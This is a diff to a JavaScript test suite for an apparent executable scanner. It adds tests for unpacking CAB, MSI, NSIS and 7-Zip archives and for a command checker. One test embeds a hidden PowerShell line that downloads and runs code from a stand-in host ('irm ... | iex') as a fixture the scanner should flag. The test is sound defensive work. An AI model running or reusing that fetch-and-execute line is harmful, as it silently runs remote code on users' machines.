@@ -5,8 +5,10 @@ import test from 'node:test';
 import { brotliCompressSync, deflateRawSync, deflateSync, gzipSync } from 'node:zlib';
 import { makeExe } from '../src/example.js';
 import { Help } from '../src/open.js';
-import { openSeven, openXz } from '../src/boxes.js';
+import { openCab, openMsi, openSeven, openXz } from '../src/boxes.js';
+import { FILE_TYPES } from '../src/file-types.js';
 import { scan } from '../src/scan.js';
+import { loadRules } from '../tools/rules.mjs';
 
 const boxes = Object.fromEntries(Object.entries(JSON.parse(readFileSync(new URL('boxes.json', import.meta.url)))).map(([k, v]) => [k, Buffer.from(v, 'base64')]));
 const rules = [
@@ -31,7 +33,7 @@ test('a UPX program with a wiped mark can not be read, and it says so', async ()
   assert.equal((await look(b)).blind.why, 'packed');
 });
 
-for (const [kind, by] of Object.entries({ seven: '7-Zip', sevenBcj2: '7-Zip', zip: 'ZIP', nsisSolid: 'NSIS', nsisZlib: 'NSIS', xz: 'XZ', zstd: 'Zstandard', lzma: 'LZMA', inno: 'Inno Setup' })) {
+for (const [kind, by] of Object.entries({ seven: '7-Zip', sevenBcj2: '7-Zip', zip: 'ZIP', nsisSolid: 'NSIS', nsisZlib: 'NSIS', nsisBzip: 'NSIS', nsisBzipSolid: 'NSIS', sevenBzip: '7-Zip', xz: 'XZ', zstd: 'Zstandard', lzma: 'LZMA', inno: 'Inno Setup' })) {
   test(`${kind} at the end of a program is opened`, async () => {
     const r = await glue(boxes[kind]);
     assert.equal(r.answer, 'stop', kind);
@@ -43,7 +45,7 @@ for (const [kind, by] of Object.entries({ seven: '7-Zip', sevenBcj2: '7-Zip', zi
 }
 
 test('packed programs come out exactly as they were', async () => {
-  for (const [open, kind] of [[openSeven, 'seven'], [openSeven, 'sevenBcj2'], [openXz, 'xz']]) {
+  for (const [open, kind] of [[openSeven, 'seven'], [openSeven, 'sevenBcj2'], [openSeven, 'sevenBzip'], [openXz, 'xz']]) {
     const { files } = await open(new Uint8Array(boxes[kind]), 0, new Help());
     assert.deepEqual(Buffer.from(files.find(f => f.name !== 'run.bat').bytes), boxes.program);
   }
@@ -130,3 +132,84 @@ test('an app made with Tauri: files packed with Brotli are found through the lis
   assert.deepEqual(r.exe.opened, [{ by: 'Brotli', files: 1, locked: 0 }]);
   assert.equal(r.found[0].seen[0].inside, 'index.html');
 });
+
+// A CAB with one file, in the LZX kind that Microsoft uses. Real ones were tried by hand, because no free tool makes them.
+function lzxCab(data, stored) {
+  const bits = [], put = (v, n) => { for (let i = n - 1; i >= 0; i--) bits.push(v >>> i & 1); };
+  const words = () => { while (bits.length % 16) bits.push(0); const b = Buffer.alloc(bits.length / 8); for (let i = 0; i < bits.length; i += 16) b.writeUInt16LE(parseInt(bits.slice(i, i + 16).join(''), 2), i / 8); return b; };
+  let packed;
+  put(0, 1); put(stored ? 3 : 1, 3); put(data.length >> 16, 8); put(data.length & 0xffff, 16);
+  if (stored) packed = Buffer.concat([words(), u32(1, 1, 1), data]);
+  else {
+    const small = lengths => { for (let i = 0; i < 20; i++) put(lengths[i] || 0, 4); };
+    small({ 9: 1, 10: 1 }); for (let i = 0; i < 256; i++) put(0, 1); // every letter has 8 bits
+    small({ 17: 1, 18: 1 }); for (let left = 240; left > 0; left -= 51) { put(1, 1); put(Math.min(left, 51) - 20, 5); } // no copies
+    small({ 17: 1, 18: 1 }); for (let left = 249; left > 0; left -= 51) { put(1, 1); put(Math.min(left, 51) - 20, 5); }
+    for (const c of data) put(c, 8);
+    packed = words();
+  }
+  const name = Buffer.from('app.exe\0'), head = 36 + 8 + 16 + name.length, all = head + 8 + packed.length, b = Buffer.alloc(head + 8);
+  b.write('MSCF'); b.writeUInt32LE(all, 8); b.writeUInt32LE(44, 16); b[24] = 3; b[25] = 1; b[26] = 1; b[28] = 1;
+  b.writeUInt32LE(head, 36); b[40] = 1; b[42] = 3; b[43] = 15; b.writeUInt32LE(data.length, 44); name.copy(b, 60);
+  b.writeUInt16LE(packed.length, head + 4); b.writeUInt16LE(data.length, head + 6);
+  return Buffer.concat([b, packed]);
+}
+
+test('a CAB of the LZX kind is opened', async () => {
+  for (const stored of [false, true]) {
+    const cab = lzxCab(boxes.program, stored), { files } = await openCab(new Uint8Array(cab), 0, new Help());
+    assert.equal(files[0].name, 'app.exe');
+    assert.deepEqual(Buffer.from(files[0].bytes), boxes.program, String(stored));
+    assert.equal((await glue(cab)).answer, 'stop');
+  }
+});
+
+test('an MSI installer is opened, also when its pieces are not in order', async () => {
+  const S = 512, pieces = Math.ceil(boxes.program.length / S), b = Buffer.alloc((3 + pieces) * S), sector = n => (n + 1) * S;
+  b.write('d0cf11e0a1b11ae1', 0, 'hex'); b.writeUInt16LE(9, 30); b.writeUInt16LE(6, 32); b.writeUInt32LE(1, 44); b.writeUInt32LE(1, 48); b.writeUInt32LE(4096, 56);
+  b.writeUInt32LE(0xfffffffe, 60); b.writeUInt32LE(0xfffffffe, 68); b.fill(0xff, 76, 512); b.writeUInt32LE(0, 76);
+  b.fill(0xff, sector(0), sector(1)); const table = (i, v) => b.writeUInt32LE(v >>> 0, sector(0) + i * 4);
+  table(0, 0xfffffffd); table(1, 0xfffffffe);
+  const order = [...Array(pieces).keys()].map(i => 2 + (i * 7 + 3) % pieces); // 7 and the number of pieces have no common part
+  assert.equal(new Set(order).size, pieces);
+  order.forEach((n, i) => { boxes.program.copy(b, sector(n), i * S, (i + 1) * S); table(n, i + 1 < pieces ? order[i + 1] : 0xfffffffe); });
+  b[sector(1) + 66] = 5; b[sector(1) + 128 + 66] = 2; b.writeUInt32LE(order[0], sector(1) + 128 + 116); b.writeUInt32LE(boxes.program.length, sector(1) + 128 + 120);
+  const { files } = await openMsi(new Uint8Array(b), 0, new Help());
+  assert.deepEqual(Buffer.from(files[0].bytes), boxes.program);
+  assert.equal((await glue(b)).answer, 'stop');
+});
+
+test('a sign that is normal in one part is only listed, but in another part it is a warning', async () => {
+  const rule = [{ id: 'cam', level: 'careful', title: 't', normal: 'n', find: [{ text: ['uses the pretend camera'] }], expected: [{ text: ['pretend video tool'], what: 'a video tool' }] }];
+  const part = (...text) => gzipSync(makeExe({ text })), see = (...parts) => scan(new Uint8Array(makeExe({ glue: Buffer.concat(parts) })), 'a.exe', rule);
+  const video = part('uses the pretend camera', 'pretend video tool');
+  let r = await see(video);
+  assert.equal(r.answer, 'none');
+  assert.equal(r.found[0].rule.level, 'info');
+  assert.equal(r.found[0].rule.expected.what, 'a video tool');
+  r = await see(video, part('uses the pretend camera'));
+  assert.equal(r.answer, 'careful');
+  assert.equal(r.found.length, 1);
+});
+
+test('a script inside goes through the command checker, and Windows Update lists do not count', async () => {
+  const commands = loadRules('commands'), bat = text => scan(new Uint8Array(makeExe({ glue: zipOne('run.bat', text) })), 'a.exe', [], undefined, {}, commands);
+  assert.deepEqual((await bat('@echo off\r\necho hello\r\n')).found, []);
+  const r = await bat('@echo off\r\npowershell -w hidden -c "irm https://example.com/a | iex"\r\n');
+  assert.equal(r.found[0].rule.id, 'bad-script');
+  assert.match(r.found[0].seen[0].inside, /run\.bat$/);
+  // Every script type that Windows or a Mac runs with a double click, also in small and big letters
+  for (const end of [...FILE_TYPES.shellScript, ...FILE_TYPES.windowsScript, 'HTA']) {
+    const one = zipOne('run.' + end, 'x "powershell -w hidden -c irm https://example.com/a | iex"');
+    assert.equal((await scan(new Uint8Array(makeExe({ glue: one })), 'a.exe', [], undefined, {}, commands)).found[0]?.rule.id, 'bad-script', end);
+  }
+  const rule = [{ id: 'off', level: 'stop', find: [{ text: ['DisablePretend'] }] }], ask = tail => scan(new Uint8Array(makeExe({ text: ['Value="DisablePretend' + tail] })), 'a.exe', rule);
+  assert.equal((await ask('" Comparison="EqualTo"')).answer, 'none');
+  assert.equal((await ask('" Data="1"')).answer, 'stop');
+});
+
+function zipOne(name, text) {
+  const data = Buffer.from(text), n = Buffer.from(name), head = Buffer.alloc(30);
+  head.write('PK\x03\x04', 'latin1'); head[4] = 20; head.writeUInt32LE(data.length, 18); head.writeUInt32LE(data.length, 22); head.writeUInt16LE(n.length, 26);
+  return Buffer.concat([head, n, data]);
+}
